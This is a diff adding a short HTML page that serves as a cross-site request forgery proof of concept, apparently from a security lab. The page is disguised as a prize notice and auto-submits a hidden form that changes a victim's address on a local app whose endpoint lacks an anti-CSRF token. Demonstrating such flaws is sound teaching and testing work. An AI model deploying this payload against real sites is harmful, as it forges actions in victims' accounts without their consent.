@@ -1,0 +1,17 @@
+<!doctype html>
+<html lang="en">
+<head><meta charset="utf-8"><title>Totally Legit Prize Page</title></head>
+<body>
+  <h1>You won a prize! Loading…</h1>
+  <!-- Attacker page served from a DIFFERENT origin (e.g. http://127.0.0.1:8081).
+       It auto-submits a cross-site POST to the app using the victim's existing
+       session cookie. The vulnerable endpoint accepts it because it has no
+       anti-CSRF token. -->
+  <form id="f" action="http://127.0.0.1:5000/settings/address" method="post">
+    <input name="line1" value="FORGED_BY_CSRF">
+    <input name="city" value="Attacker City">
+    <input name="postal_code" value="9999">
+  </form>
+  <script>document.getElementById('f').submit();</script>
+</body>
+</html>
